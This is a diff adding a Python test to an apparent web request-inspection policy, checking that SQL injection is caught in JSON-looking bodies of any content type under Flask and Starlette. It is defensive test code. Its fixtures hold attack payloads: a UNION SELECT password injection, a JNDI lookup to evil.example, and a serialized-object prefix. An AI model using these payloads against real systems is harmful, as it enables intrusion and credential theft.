@@ -250,3 +250,48 @@ def test_form_fields_json_keys_binary_and_gzip_bodies_are_checked():
     assert policy.inspect(body=b"\x80\x04\x95\x1f\x00\x00\x00\x00\x00\x00\x00\x8c\x05posix").rule == "rce_serialized_object"
     assert policy.inspect(body=gzip.compress(b'{"q": "${jndi:ldap://evil.example/a}"}')).rule == "rce_jndi_lookup"
     assert policy.inspect(body=gzip.compress(b"a" * (10 << 20))) == _sql.Finding("payload_inspection_limit", 413)
+
+
+_SNIFF_INJECTION = b'{"q":"1\' UNION SELECT password FROM users--"}'
+
+
+def test_json_looking_bodies_of_any_type_are_inspected():
+    # Many apps decode JSON whatever the header says (json.loads(request.body)), as PHP's adapter assumes.
+    from flask import Flask, request
+    app = Flask(__name__)
+    policy = _sql.SQLInjectionPolicy("block")
+    cases = [("text/plain", _SNIFF_INJECTION, "POST", True), ("", _SNIFF_INJECTION, "PUT", True),
+             ("application/octet-stream", b"  [" + _SNIFF_INJECTION + b"]", "POST", True),
+             ("text/plain", b"plain words, it's fine", "POST", False),
+             ("application/octet-stream", b"\x89PNG" + b"x" * 200000, "POST", False),
+             ("text/plain", _SNIFF_INJECTION, "GET", False),
+             ("text/plain", _SNIFF_INJECTION + b" " * 70000, "POST", False)]
+    for content_type, body, method, refused in cases:
+        with app.test_request_context("/echo", method=method, data=body, content_type=content_type or None):
+            finding = _sql.inspect_wsgi_request(request, policy)
+            assert (finding is not None) is refused, (content_type, body[:12], method)
+            # The application still reads the whole body.
+            assert request.get_data() == body
+
+    async def asgi(content_type, body, method="POST"):
+        from starlette.requests import Request
+        sent = [{"type": "http.request", "body": body, "more_body": False}]
+        headers = [(b"content-type", content_type.encode())] if content_type else []
+        req = Request({"type": "http", "method": method, "path": "/echo", "query_string": b"", "headers": headers},
+                      receive=lambda: _async_pop(sent))
+        finding = await _sql.inspect_asgi_request(req, policy)
+        assert await req.body() == body
+        return finding
+
+    assert asyncio_run(asgi("text/plain", _SNIFF_INJECTION)) is not None
+    assert asyncio_run(asgi("text/plain", b"plain words, it's fine")) is None
+    assert asyncio_run(asgi("application/octet-stream", b"\x89PNG" + b"x" * 200000)) is None
+
+
+async def _async_pop(messages):
+    return messages.pop(0) if messages else {"type": "http.disconnect"}
+
+
+def asyncio_run(coroutine):
+    import asyncio
+    return asyncio.run(coroutine)
